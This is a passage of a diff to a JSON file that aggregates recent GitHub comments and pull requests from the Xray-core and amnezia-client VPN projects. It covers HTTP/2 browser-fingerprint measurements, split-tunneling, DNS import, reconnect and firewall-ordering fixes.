pc=0x8844c\npanic({0x2086d88, 0x221ffb0})\n\truntime/panic.go:853 +0x150 fp=0x459d9f8 sp=0x459d9a8 pc=0xdd63c\nruntime.panicmem(...)\n\truntime/panic.go:336\nruntime.sigpanic()\n\truntime/signal_unix.go:931 +0x4b4 fp=0x459da28 sp=0x459d9f8 pc=0xe134c\n```\n\n</details>\n"
+    },
+    {
+     "id": 8044210935,
+     "issue": 7751,
+     "issue_title": "CLI: Reject empty command argument without panicking and fix unknown-command diagnostics",
+     "created_at": "2026-12-24T19:35:35Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7751#issuecomment-8044210935",
+     "body": "我需要合并一些垃圾commit"
+    },
+    {
+     "id": 8043693073,
+     "issue": 7753,
+     "issue_title": "FinalMask: support TCP and TLS connections to TURN servers",
+     "created_at": "2026-12-24T19:14:09Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/issues/7753#issuecomment-8043693073",
+     "body": "第一次点开finalmask的代码 这里面有的AI烂设计令人汗颜 哎。。。"
+    },
+    {
+     "id": 8043631548,
+     "issue": 7760,
+     "issue_title": "Hysteria inbound: An online client gets no traffic after `RemoveUser` + `AddUser`",
+     "created_at": "2026-12-24T19:11:35Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/issues/7760#issuecomment-8043631548",
+     "body": "这算是hy的硬掰开传输的proxy验证的副作用吧\n但是什么情况下需要在一个QUIC连接的生命周期内反复增删用户呢"
+    },
+    {
+     "id": 8043501690,
+     "issue": 7753,
+     "issue_title": "FinalMask: support TCP and TLS connections to TURN servers",
+     "created_at": "2026-12-24T19:06:12Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/issues/7753#issuecomment-8043501690",
+     "body": "不行我重新看了下tcp turn不符合tcpmask的设计路径"
+    },
     {
      "id": 8042285408,
      "issue": 7756,
@@ -868,92 +957,187 @@
      "user": "vincentng295",
      "url": "https://github.com/XTLS/Xray-core/issues/7741#issuecomment-7977081422",
      "body": "No log no fix"
-    },
-    {
-     "id": 7970873785,
-     "issue": 7733,
-     "issue_title": "common/http2: Add Firefox imitation, which is used with a Firefox fingerprint",
-     "created_at": "2026-12-22T22:54:59Z",
-     "user": "4RH1T3CT0R7",
-     "url": "https://github.com/XTLS/Xray-core/pull/7733#issuecomment-7970873785",
-     "body": "@RPRX yes, i have both, tested safari 27.3 on a mac and 27.2 on an iphone. on upload the TLS records are full, 16406 on the wire, same as chrome. DATA is 16374, and every 128 KB of the body ends with a DATA of 80 bytes, so there is a small record after every 8 full ones on the mac, after 8 to 48 on the iphone. it doesn't go larger when the server allows it. so 16300 from your plan fits both chrome and safari, only firefox needs less\n\nthe rest of its h2 is different from chrome. our safari fingerprint has the right ClientHello, it matches both devices, but the h2 after it is chromium's and the User-Agent is chrome's. i can add safari the same way after this PR, if you want it\n\n```\n                      chrome 159                           safari 27, mac and iphone\nfull DATA             16375                                16374\nSETTINGS              1:65536 2:0 4:6291456 6:262144       2:0 3:100 4:2097152 9:1\nfirst WINDOW_UPDATE   15663105                             10420225\npseudo headers        method authority scheme path         method scheme authority path\n```\n"
-    },
-    {
-     "id": 7970661000,
-     "issue": 7259,
-     "issue_title": "REALITY server >= v26.9.8 rejects client fingerprint edge (\"received real certificate\"); works on v26.7.28",
-     "created_at": "2026-12-22T22:47:24Z",
-     "user": "RPRX",
-     "url": "https://github.com/XTLS/Xray-core/issues/7259#issuecomment-7970661000",
-     "body": "https://github.com/XTLS/Xray-core/issues/7738#issuecomment-7970417654"
-    },
-    {
-     "id": 7970417654,
-     "issue": 7738,
-     "issue_title": "[Feature Request] 浙江电信周期性丢弃多段 MLKEM768 ClientHello，建议 REALITY 服务端提供允许经典 X25519 单包的可选开关",
-     "created_at": "2026-12-22T22:38:49Z",
-     "user": "RPRX",
-     "url": "https://github.com/XTLS/Xray-core/issues/7738#issuecomment-7970417654",
-     "body": "不会加，就像之前的默认限制客户端版本号，没用，一堆教程教你写 v1.0.0，开了这个口子又会有教程出来：修改服务端配置以兼容畸形指纹\n\n运营商的问题，建议投诉，发不了 x25519mlkem768 等后量子密钥交换已经是安全问题了，~~手握秘密最新研究成果的前沿 AI 公司们表示谴责~~"
-    },
-    {
-     "id": 7970298725,
-     "issue": 7738,
-     "issue_title": "[Feature Request] 浙江电信周期性丢弃多段 MLKEM768 ClientHello，建议 REALITY 服务端提供允许经典 X25519 单包的可选开关",
-     "created_at": "2026-12-22T22:34:50Z",
-     "user": "Fangliding",
-     "url": "https://github.com/XTLS/Xray-core/issues/7738#issuecomment-7970298725",
-     "body": "丢 x25519mlkem768 和全局阻断没什么区别 chrome 早好久之前就在发这种CH了\n如果你不用reality的话随时可以使用 fingerprint: unsafe + curvePreference 来发送仅x25519或者其他曲线的CH"
-    },
-    {
-     "id": 7970149431,
-     "issue": 7738,
-     "issue_title": "[Feature Request] 浙江电信周期性丢弃多段 MLKEM768 ClientHello，建议 REALITY 服务端提供允许经典 X25519 单包的可选开关",
-     "created_at": "2026-12-22T22:29:35Z",
-     "user": "JohnsonGond",
-     "url": "https://github.com/XTLS/Xray-core/issues/7738#issuecomment-7970149431",
-     "body": "上海电信，有类似表现，目前停留在7月份版本没有跟进最新更新，同问解法"
-    },
-    {
-     "id": 7969949564,
-     "issue": 7733,
-     "issue_title": "common/http2: Add Firefox imitation, which is used with a Firefox fingerprint",
-     "created_at": "2026-12-22T22:22:30Z",
-     "user": "RPRX",
-     "url": "https://github.com/XTLS/Xray-core/pull/7733#issuecomment-7969949564",
-     "body": "https://github.com/XTLS/Xray-core/issues/7659#issuecomment-7793142354 如果要同时兼顾 Firefox 的情况，buf.Size 统一改为 15900 的话会导致非 XTLS 时模拟 Chrome h2 的 record size 分布范围少几百，~~算是弱特征但可以检测配置分情况~~，而 XTLS 则需要检测内层 Client Hello 指纹为 Firefox 特征时 RAW 自动使用 Firefox Client Hello 指纹以匹配后续裸奔，~~要不是得有个备用方案真不想管这个快没人用的浏览器，市场份额快跌没了~~\r\n\r\n~~虽然仅浏览网页的话不太会产生大量数据上传，XDRIVE 那个是服务端上传也无所谓~~，你有机器测一下 Mac iOS Safari 的情况吗"
-    },
-    {
-     "id": 7968116053,
-     "issue": 7733,
-     "issue_title": "common/http2: Add Firefox imitation, which is used with a Firefox fingerprint",
-     "created_at": "2026-12-22T21:20:19Z",
-     "user": "4RH1T3CT0R7",
-     "url": "https://github.com/XTLS/Xray-core/pull/7733#issuecomment-7968116053",
-     "body": "@romanrublev thanks, that's the window. a small request waits behind what is already on the way for the download, up to 12 MiB with firefox and 6 with chromium, so when loss pulls the speed down it waits about twice as long. i get the same without loss on a slow link, and with 6 MiB set in h2Params it's gone\n\nfirefox itself has the same window, so i'd keep it as the default. who needs the latency more can set MaxReceiveBufferPerStream in h2Params\n\n```\n30 Mbps, 40 ms RTT, one connection   small requests p50 / p99\nchromium                             3.28 / 3.67 s\nfirefox                              4.92 / 5.45 s\nfirefox, 6 MiB in h2Params           3.41 / 3.68 s\n```\n"
-    },
-    {
-     "id": 7967457482,
-     "issue": 7733,
-     "issue_title": "common/http2: Add Firefox imitation, which is used with a Firefox fingerprint",
-     "created_at": "2026-12-22T20:58:43Z",
-     "user": "4RH1T3CT0R7",
-     "url": "https://github.com/XTLS/Xray-core/pull/7733#issuecomment-7967457482",
-     "body": "@RPRX that's firefox's own number, [network.http.http2.chunk-size](https://github.com/mozilla-firefox/firefox/blob/release/modules/libpref/init/StaticPrefList.yaml#L16998-L17000) is 16000 by default, and no DATA from firefox 162 in my capture is larger, the full ones are all 16000. it isn't made to fill a TLS record like 16375 in chrome\n"
-    },
-    {
-     "id": 7965463819,
-     "issue": 7740,
-     "issue_title": "Refactor: Use built-in `min` and `max`",
-     "created_at": "2026-12-22T19:53:50Z",
-     "user": "Fangliding",
-     "url": "https://github.com/XTLS/Xray-core/pull/7740#issuecomment-7965463819",
-     "body": "写if判断和用min/max属于编写者自己的偏好 个人认为不属于坏味"
     }
    ]
   },
   "amnezia-vpn/amnezia-client": {
    "issues": [
+    {
+     "number": 3640,
+     "title": "feat(windows): app split tunneling \"Via VPN\" mode",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T22:02:15Z",
+     "updated_at": "2026-12-24T22:02:15Z",
+     "user": "DmitryTarasov91",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3640",
+     "body": "## Summary\n\nOn Windows, app split tunneling only supported \"Directly\" (listed apps bypass the VPN). This PR adds the \"Via VPN\" mode: only the listed apps go through the VPN, everything else goes directly. The mode selector on the app split tunneling page is now enabled on Windows.\n\nSupported: AmneziaWG (incl. AWG 2.0), WireGuard, XRay (incl. Shadowsocks over XRay), OpenVPN. IPsec (IKEv2) has no app split tunneling at all, so in this mode it keeps sending all traffic through the VPN, and the page says so.\n\n## How it works\n\nThe Mullvad split tunnel driver can only move listed apps from the \"tunnel\" address to the \"internet\" address. In \"Via VPN\" mode the adapter addresses are registered swapped: the physical adapter as the tunnel and the VPN adapter as the internet. The driver then binds the listed apps to the VPN address and blocks them on the physical one.\n\nThe system default route stays on the physical adapter. The VPN adapter gets an IPv4 default route with metric 9000: ordinary sockets never pick it, while sockets the driver binds to the VPN address leave through it (strong host model). I checked the driver source (v1.2.5.0): it compares only IP addresses and never looks at interfaces, so the swap is valid for it. IPv6 is left out of the driver config because IPv6 is blackholed while the VPN is up, as before.\n\n## Changes\n\n- `WindowsSplitTunnel`: `start()` takes the mode and swaps the addresses; `excludeApps()` is renamed to `setApps()`.\n- `WindowsDaemon`: the duplicated logic of `run()` and `activateSplitTunnel()` is merged into `applySplitTunnel()`; adds and removes the fallback route; new `deactivateSplitTunnel()`.\n- AWG/WireGuard (`WireguardUtilsWindows`, `LocalSocketController`): in this mode no IPv4 `0.0.0.0/0` route with metric 0, no default route capture and no global kill switch. The peer still gets `0.0.0.0/0` as allowed IPs. DNS servers get `/32` routes through the tunnel so AmneziaDNS stays reachable.\n- XRay and OpenVPN: no \"all traffic\" routes and no global kill switch in this mode. OpenVPN drops `redirect-gateway` and ignores a pushed one. The new IPC slot `disablePeerTraffic()` resets the driver on disconnect: without it, listed apps would keep being bound to the address of the removed adapter and lose network access.\n- `VpnConnection`: on Windows the mode is passed for every protocol except IKEv2.\n- `InterfaceConfig`: new `vpnEnabledApps` list next to `vpnDisabledApps`.\n- The Windows hint on the page is replaced and translated into all languages.\n\n## Known limitations\n\n- The global kill switch is not used in this mode. Listed apps are still blocked outside the tunnel by the driver.\n- Listed apps cannot open TCP connections to LAN hosts: the driver does not redirect connections to local addresses, and its block filter then drops them (fail-closed, no leak).\n- Combining it with site split tunneling in \"all sites except\" mode sends all traffic through the VPN again.\n- A native WireGuard/AWG config with custom `AllowedIPs` limits listed apps to those ranges.\n\n## Testing\n\n- Windows 11, MSVC 2022, Qt 6.10.1: the client, service and tests build.\n- `ctest`: 29/31 pass. `XrayGeneratorMatrixTest` and `XrayConfigModelTest` fail the same way on unmodified `dev` (checked with `git stash`), so they are not related to this change.\n- `lrelease`: all `.ts` files finished, 0 unfinished.\n- Manual, AmneziaWG on Windows 11: a browser on the list shows the server IP, a browser not on the list shows the ISP IP, and both work after disconnecting.\n- Not tested manually: XRay, OpenVPN, WireGuard.\n\n🤖 Generated with [Claude Code](https://claude.com/claude-code)\n"
+    },
+    {
+     "number": 3600,
+     "title": "fix(macos): skip secondary Wi-Fi reconnects while Ethernet stays primary",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-16T14:19:51Z",
+     "updated_at": "2026-12-24T21:50:42Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3600",
+     "body": "## Problem\n\nA BSSID change on secondary Wi-Fi can restart the VPN protocol even when Ethernet remains primary. I observed seven pairs of BSSID events in 57 minutes. The primary IPv4 interface stayed on Ethernet.\n\n## Environment\n\n- macOS 27.2.1, Apple silicon (arm64)\n- AmneziaVPN 5.1.1.10, desktop service, AmneziaWG\n- Gigabit USB Ethernet as the primary IPv4 interface, Wi-Fi enabled\n\n## Steps to reproduce\n\n1. Connect the Mac to Ethernet. Keep Wi-Fi enabled.\n2. Run `route -n get default` and check that the default IPv4 route uses Ethernet.\n3. Connect AmneziaVPN with an AmneziaWG profile.\n4. Let the secondary Wi-Fi interface join or leave an access point. Check that macOS reports a BSSID change and Ethernet stays primary.\n5. Compare the BSSID event with the client log. Repeat with the patched watcher and count `networkChanged` signals.\n\n**Expected.** The watcher checks Wi-Fi and leaves the tunnel running when the primary Ethernet network stays the same.\n\n**Actual.** The original watcher emits `networkChanged` for each BSSID event. The client stops and starts the VPN protocol.\n\n## Change\n\nThe watcher compares the primary IPv4 and IPv6 records from SystemConfiguration. When it observes different values, it discards the previous snapshot. Repeated notifications with identical values do not invalidate the snapshot.\n\nThe watcher skips the reconnect only when the records still identify the same Ethernet service and the event comes from another interface. Missing data, mixed paths and observed primary network changes keep the reconnect. Wake handling stays unchanged.\n\n## Runtime evidence\n\nThe installed client and a separate process with the patched delegate received the same two live CoreWLAN events. Ethernet stayed primary throughout. The test process counted Qt signals without controlling the tunnel.\n\nSanitized excerpts below use milliseconds from the first macOS event. I replaced interface names and omitted duplicate warnings.\n\n```text\n   +0 ms  macOS      bssid changed: <wifi>\n  +27 ms  patched    Skipping BSSID reconnect on unchanged Ethernet\n +359 ms  installed  Reconnect triggered on Reconnecting during inappropriate state: %2; ignoring slot\n+3807 ms  macOS      bssid changed: <wifi>\n+3836 ms  patched    Skipping BSSID reconnect on unchanged Ethernet\n+4209 ms  installed  Reconnect triggered on Reconnecting during inappropriate state: %2; ignoring slot\n```\n\nThe warnings show that the installed client was already reconnecting. They do not count restarts. The patched process reported `received=2 emitted=0`.\n\n## Verification\n\n- Built the desktop client and service with Qt 6.10.2 for arm64 and x86_64.\n- Replayed two secondary Wi-Fi events against the service objects. The original handler emitted two signals. The patched handler emitted none.\n- `BssidChangeTest` passed for Ethernet, Wi-Fi, IPv6-only, split paths, service changes and incomplete data. For a build in `build`, run `ctest --test-dir build/client/tests -R '^BssidChangeTest$' --no-tests=error --output-on-failure`.\n- CTest passed 30 of 32 tests. Both `XrayGeneratorMatrixTest` and `XrayConfigModelTest` failed with the same four assertions on base commit `48ce479`.\n\nI did not replace the installed service, test a physical Wi-Fi-to-Ethernet handoff or test every profile type. If macOS combines rapid changes, the watcher can only compare the values it receives.\n"
+    },
+    {
+     "number": 3211,
+     "title": "fix(import): keep the DNS server from a WireGuard config with one address",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-09-24T12:40:05Z",
+     "updated_at": "2026-12-24T21:08:52Z",
+     "user": "izhddm",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3211",
+     "body": "Fixes #2481\n\nThe DNS of an imported WireGuard / AmneziaWG config is taken with this regex in `extractWireGuardConfig()`:\n\n```\n\"DNS = (\\d+.\\d+.\\d+.\\d+).*(\\d+.\\d+.\\d+.\\d+)\"\n```\n\nIt needs exactly two IPv4 addresses and the literal `DNS = ` spelling. `DNS = 192.168.12.1` from the issue, `DNS = 172.16.3.254` from the later comment, or `DNS=10.0.0.1,10.0.0.2` do not match, so the DNS from the file is dropped and `NativeServerConfig::getDnsPair()` falls back to the app DNS (1.1.1.1 / 1.0.0.1 by default). That is exactly the traffic to 1.1.1.1:53 seen in the tcpdump in the issue, and why the `DNS = X, X` workaround helps.\n\nThe function already splits the config into key/value pairs, so the value of `DNS` is parsed from there as a comma separated list, keeping the IPv4 entries (IPv6 resolvers and search domains are skipped, as before).\n\nWith a single resolver it is used for both slots. Leaving the second one empty is not enough: `getDnsPair()` would fill it with the app's secondary DNS again and part of the queries would still go to Cloudflare. Several platforms also expect two values (iOS WGConfig writes `DNS = dns1, dns2`, desktop adds routes for both).\n\nAdded a data-driven test to MultipleImportsTest: single address, pair, no spaces, IPv6 + search domain, no DNS line.\n"
+    },
+    {
+     "number": 3494,
+     "title": "fix(vpn): keep the protocol alive while a service call waits",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-11-19T07:44:37Z",
+     "updated_at": "2026-12-24T21:08:50Z",
+     "user": "sedooj",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3494",
+     "body": "Fixes #3042.\n\nRelated: #2933 and the reports in it describe the kernel-level deadlock around `tun2socks`/`utun` on macOS; this change does not address that, only the use-after-free in the client.\n\n## Problem\n\nOn macOS (AmneziaVPN 5.1.0, macOS 26.2, Xray protocol) the app crashes after the Mac sleeps and the Wi-Fi network changes, while the VPN is reconnecting. Two crash reports, symbols only:\n\n- `SIGSEGV`: `VpnConnection::reconnectToVpn` → `XrayProtocol::stop` → `VpnProtocol::setConnectionState` → `VpnProtocol::connectionStateChanged` (the fault is inside the signal emission)\n- `SIGBUS`: `VpnConnection::connectToVpn` → `XrayProtocol::start` → `XrayProtocol::startTun2Socks` → `QString::arg` (copying a garbage `QString` member)\n\nBoth look like a freed `XrayProtocol` that is still used.\n\n## Cause\n\n`QRemoteObjectPendingCall::waitForFinished()` runs a nested `QEventLoop` ([qremoteobjectreplica.cpp](https://github.com/qt/qtremoteobjects/blob/dev/src/remoteobjects/qremoteobjectreplica.cpp), `QConnectedReplicaImplementation::waitForFinished`). `stop()` and `start()` make several such calls, so while they wait, queued slots of `VpnConnection` run on the same thread: `disconnectFromVpn`, `connectToVpn` and another `reconnectToVpn` (the service emits `networkChanged` and `wakeup` together after wake). `disconnectFromVpn` and `connectToVpn` drop the last reference to `m_vpnProtocol`, the protocol is destroyed, and `stop()`/`start()` go on using it when the nested loop returns.\n\n## Change\n\n`reconnectToVpn`, `connectToVpn` and `disconnectFromVpn` keep their own reference to the protocol for the duration of the call. After `stop()`/`start()` they check that `m_vpnProtocol` is still the same object and otherwise leave the new state alone (no restart of a protocol that was replaced, no reset of a newer connection).\n\n## Verification\n\n- A small model with real Qt: a protocol whose `stop()` runs a nested event loop in which the owner drops its pointer, built with AddressSanitizer. The current pattern gives `heap-use-after-free` in `stop()`; the pattern from this change runs clean.\n- `git clang-format` reports nothing on the changed lines.\n- Not done: the full client was not built or run, and the sleep + network change scenario was not reproduced end to end. The change is small, but please test it on a Mac if you can.\n\n## Not covered\n\nIf `disconnectFromVpn` runs while `XrayProtocol::start()` waits for the service, `start()` still goes on to start tun2socks afterwards. That is a separate change in `xrayProtocol.cpp`.\n"
+    },
+    {
+     "number": 3140,
+     "title": "fix: flush dns cache instead of restarting the resolver",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-09-07T03:24:21Z",
+     "updated_at": "2026-12-24T21:08:48Z",
+     "user": "SPTApyo",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3140",
+     "body": "RouterLinux::flushDns restarts the whole resolver service, and it is called on every connect and every disconnect from VpnConnection. Restarting systemd-resolved drops the DNS cache for the entire machine and briefly breaks name resolution for every other process, which is a lot more than flushing the VPN's stale entries needs to do.\n\nIt now calls `resolvectl flush-caches`, which does exactly that job without a restart. It has been available since systemd 239. The nscd branch uses `nscd -i hosts` for the same reason, and systemd-resolved is checked first since it is the resolver in use on current systems.\n\nThe result of the command is also checked now. The previous version returned true unconditionally, so the \"Failed to flush DNS\" branch in the caller was unreachable even when the command failed.\n\nSecond commit is unrelated cleanup in the same area: a dead `else if (false)` logging branch in LinuxFirewall::execute, and a loop in killswitch that called `split('/')` three times per entry.\n"
+    },
+    {
+     "number": 3551,
+     "title": "allow the VPN server through site-based split tunneling firewall",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-02T14:33:46Z",
+     "updated_at": "2026-12-24T21:08:46Z",
+     "user": "dstrigin",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3551",
+     "body": "Fixes #3447.\n\n## Summary\n\nIn \"only listed sites\" mode the site list becomes `120.blockNets` rejects, while `110.allowNets` is empty and installed *after* it. The endpoint is deliberately routed outside the tunnel, so the handshake to the server matches a site range when that range covers the server address, and the app's own firewall rejects it.\n\n```text\npacket to <server>:<port> out of the physical NIC\n  200.allowVPN   (-o amn0+)             no match\n  120.blockNets  (-d <site range>)      REJECT   -> sendmmsg: EPERM\n  110.allowNets  (-d <server>)          unreachable, chain comes later\n```\n\n```diff\n client/platforms/linux/daemon/\n ├── linuxfirewall.cpp        # 110.allowNets installed before 120.blockNets\n └── wireguardutilslinux.cpp  # blockNets branch also allows m_serverIpv4AddrIn\n```\n\nAfter:\n\n```text\n  110.allowNets  (-d <server>)          ACCEPT   -> handshake -> latest handshake\n  120.blockNets  (-d <site range>)      still rejects leaks outside the tunnel\n```\n\nNo change to routes, `allowed_ip`, DNS or keepalive. \"All sites\" and \"all except listed\" modes keep `120.blockNets` disabled, so the reorder is a no-op for them.\n\n## Evidence\n\n**Before** (5.1.1.10, site range covering the server address):\n\n```text\nWireguardGo : ERROR: (amn0) peer(...) - Failed to send handshake initiation:\n              write udp 0.0.0.0:52483: sendmmsg: operation not permitted\nDaemon : Checking for handshake...\n```\n\n`awg show`: interface up, peer configured, `persistent keepalive: 25-35`, no `latest handshake`. Removing the range from the site list makes the tunnel connect, which confirms the reject in the handshake path.\n\n**After** (with this patch):\n\n```console\n$ sudo iptables -L amnezia.anchors -n --line-numbers | grep -E 'allowNets|blockNets'\n# 110.allowNets must appear before 120.blockNets\n\n$ sudo iptables -S amnezia.a.110.allowNets\n-A amnezia.a.110.allowNets -d <server>/32 -j ACCEPT\n```\n\n## Merge Danger\n\n**Door:** two-way — two rule-order/param changes, reverted by `git revert`.\n\n**Blast Radius:** narrow — Linux kill switch and site-based split tunneling only.\n\n- Strict kill switch users keep the old chain order until the chains are reinstalled (reboot, or toggle strict kill switch off/on); the non-strict path calls `LinuxFirewall::uninstall()` on disconnect.\n- macOS has the same defect (`blockNets` before `allowNets`, no endpoint exemption) and is not touched here."
+    },
+    {
+     "number": 3231,
+     "title": "fix: handle large Linux route dumps",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-09-28T11:02:48Z",
+     "updated_at": "2026-12-24T21:08:44Z",
+     "user": "ansalim01",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3231",
+     "body": "## Summary\n- read multipart Linux route dumps without overflowing the original 8 KiB buffer\n- select only the IPv4 default route from matching netlink responses\n- skip empty WireGuard endpoint addresses and fail activation when endpoint exclusion cannot be installed\n- add a Linux regression test for default-gateway discovery\n\n## Root cause\nOn systems with a larger routing table, such as Ubuntu 24.04 with container or bridge routes, the `RTM_GETROUTE` dump exceeded the fixed 8192-byte buffer. The receive loop then failed before parsing the existing default route. `LinuxRouteMonitor` consequently skipped the VPN endpoint exclusion route, after which the `/1` full-tunnel routes sent the WireGuard transport back into `amn0`.\n\nAn empty IPv6 endpoint was also passed to `IPAddress`, producing the unrelated `/999999` warning.\n\n## Validation\n- reproduced with AmneziaVPN 5.0.3.0 / `amnezia-awg2` on Ubuntu 24.04\n- regression test passed on Ubuntu 24.04 with 300 additional routes, making the dump larger than the original 8 KiB buffer\n- `git diff --check` passes\n- verified that the broad routing implementation remains unchanged; this is a focused hotfix"
+    },
+    {
+     "number": 3603,
+     "title": "fix(linux): restore the VPN endpoint exclusion route when the uplink returns",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-16T17:09:03Z",
+     "updated_at": "2026-12-24T21:08:42Z",
+     "user": "vologn4mor",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3603",
+     "body": "\nFixes #3037. Complements #3282.\n\n## Problem\n\nOn Linux with AmneziaWG/WireGuard, the daemon adds an exclusion route to the VPN endpoint via the physical gateway, next to the `0.0.0.0/1` + `128.0.0.0/1` routes into `amn0`. The exclusion route goes missing in two cases:\n\n- **The uplink goes down while connected (suspend, Wi-Fi drop).** The kernel deletes the route together with the uplink's address, and nothing adds it back when the uplink returns.\n- **There is no default gateway at connect time** (autoconnect at boot, connecting right after resume). `LinuxRouteMonitor` logs `No default gateway available, skipping exclusion route` and never retries.\n\nEither way, packets to the endpoint follow the `/1` routes into the tunnel itself. The UI keeps showing \"Connected\", but no traffic passes until the user reconnects by hand.\n\n## Change\n\n`LinuxRouteMonitor` keeps the exclusion routes it was asked for, including ones it could not install yet. It subscribes to `RTMGRP_IPV4_ROUTE`, and whenever a new default route appears in the main table on an interface other than `amn0`, it re-adds those routes via the current gateway. This also covers moving to a network with a different gateway.\n\nThis PR does not touch the reconnect that is triggered while the system goes to sleep; #3282 fixes that. The two changes are independent and were tested together.\n\n## Testing\n\n- **Uplink loss, reproduced and fixed.** Network namespaces with a tun `amn0` and the same `/1` routes. Taking the uplink down (address flushed) and bringing it back (address and default route restored) leaves the endpoint routed into `amn0`. With this change, after the default route returns, the endpoint goes via the uplink again. After switching to another subnet and gateway, the route follows the new gateway.\n- **No gateway at connect time** (#3037). The exclusion route is requested before the uplink has a default route: the existing \"skipping exclusion route\" path is taken. Once the default route appears, the route is installed via the gateway.\n- **Real machine.** On a real CachyOS (Arch-based) machine with an AmneziaWG server, together with the change from #3282: suspend and resume restore traffic with no manual action, and the UI stays \"Connected\".\n- **Build and tests.** Built the full project and ran `ctest`. The only failures are `XrayGeneratorMatrixTest` and `XrayConfigModelTest`, which fail the same way on `dev`.\n\n🤖 Generated with [Claude Code](https://claude.com/claude-code)\n"
+    },
+    {
+     "number": 3638,
+     "title": "fix(linux): keep the tunnel when only the NetworkManager state changes",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T20:48:43Z",
+     "updated_at": "2026-12-24T20:53:52Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3638",
+     "body": "Related to #3110. This PR covers WireGuard and AmneziaWG only.\n\n## Problem\n\nNetworkManager checks the internet connection at intervals. If one check fails, its state changes from `CONNECTED_GLOBAL` to `CONNECTED_SITE` and back. The network path stays the same, but the service emits `networkChanged()` and the client restarts the tunnel.\n\nI saw this on Arch Linux and on Ubuntu 24.04. During the failed check, NetworkManager also adds 20000 to the metric of the default route. It restores the metric later. Thus a simple comparison of the routes before and after is not sufficient.\n\n## Change\n\nThe service records the network path when the tunnel connects and each time it emits `networkChanged()`. It compares this record with the path in `CONNECTED_SITE` and after the return to `CONNECTED_GLOBAL`.\n\nIt ignores the return only if all these conditions are true:\n\n- The addresses and routes are the same as before, and no rule changed. The IPv6 addresses and routes that the kernel adds for `amn0` are an exception.\n- The only route change in the netlink messages is the metric change of the IPv4 default route by 20000 and its return.\n- The tunnel receives and sends packets in the second after the return.\n\nIn other cases the service emits `networkChanged()`. This includes a new gateway, a new source address, a new rule and a read error.\n\n## Result\n\nI used Ubuntu 24.04 arm64 with a full client, a WireGuard tunnel, Ethernet and Wi-Fi that was on but not connected. A TCP connection sent data through the tunnel during the test.\n\n| Condition | Restarts on `dev` (e99f13b) | Restarts with this PR |\n| --- | ---: | ---: |\n| No change in the network | 3 of 3 | 0 of 4 |\n| A temporary IPv6 route | 1 of 1 | 1 of 1 |\n\nIn the cycles without a network change, the longest TCP reply took 1474 ms on `dev` and 6 ms with this PR.\n\nI also ran 70 event sequences against the watcher on Arch Linux x86_64 and on Ubuntu arm64. They include gateway changes, rule changes, two default routes and late IPv6 addresses on `amn0`.\n\n## Limits\n\n- The filter works only for `amn0`, that is for WireGuard and AmneziaWG. Xray with `tun2`, as in #3110, still restarts.\n- An idle tunnel still restarts, because the traffic check finds no packets.\n- If NetworkManager also changes the metric of the IPv6 default route, the tunnel still restarts.\n- The traffic check takes one second. If the state changes again in that second, the service waits for the next `CONNECTED_GLOBAL` state.\n- If Wi-Fi is connected, the service restarts the tunnel as before. The first cycle after a Wi-Fi disconnect also restarts it.\n- I tested the full client on Ubuntu only. On Arch I tested only the watcher.\n\nThis is a draft because the change is large. I want to know if you agree with this approach before I continue.\n"
+    },
+    {
+     "number": 3639,
+     "title": "Xray sends a request from the old session after a disconnect",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-24T20:50:32Z",
+     "updated_at": "2026-12-24T20:50:32Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3639",
+     "body": "## Describe the bug\n\nAfter a disconnect, Xray can still send a request from the old session to the VPN server.\n\n`amnezia_xray_stop()` closes the sockets that exist at that moment. An outbound that waits for a retry has no socket. It dials again after the stop and sends the old request.\n\nI found this on Ubuntu 24.04 when I examined slow reconnects. A request timed out in the client while the server was not available. I then disconnected the VPN. When the server was available again, it received that request, although the client was disconnected. A new socket in the `SYN-SENT` state appeared after the stop.\n\n## To reproduce\n\n1. Start the Xray library with a SOCKS inbound and a VLESS outbound over TCP. Use a server port that is closed.\n2. Send one request through SOCKS.\n3. Call `amnezia_xray_stop()` 250 ms later.\n4. Open the server port immediately after the stop.\n\nThe server port receives a connection with data after the stop.\n\n| Transport | Late connections after the stop |\n| --- | ---: |\n| TCP | 5 of 5 |\n| TCP with `mux` | 5 of 5 |\n| XHTTP | 0 of 5 |\n\nI used `amnezia-xray-bindings` at `7a72a6b` with Xray core v1.260728.0. The steps use only the loopback interface, and I ran them on macOS arm64.\n\n## Expected behavior\n\nAfter `amnezia_xray_stop()` returns, the old session does not open new connections.\n\n## Cause\n\n`amnezia_xray_configure()` calls `core.New()`, which uses `context.Background()`. No code cancels this context. `Close()` stops the listeners, but it does not stop an outbound that retries.\n"
+    },
+    {
+     "number": 3637,
+     "title": "fix(openvpn): do not read past the end of a partial management line",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T20:48:37Z",
+     "updated_at": "2026-12-24T20:48:37Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3637",
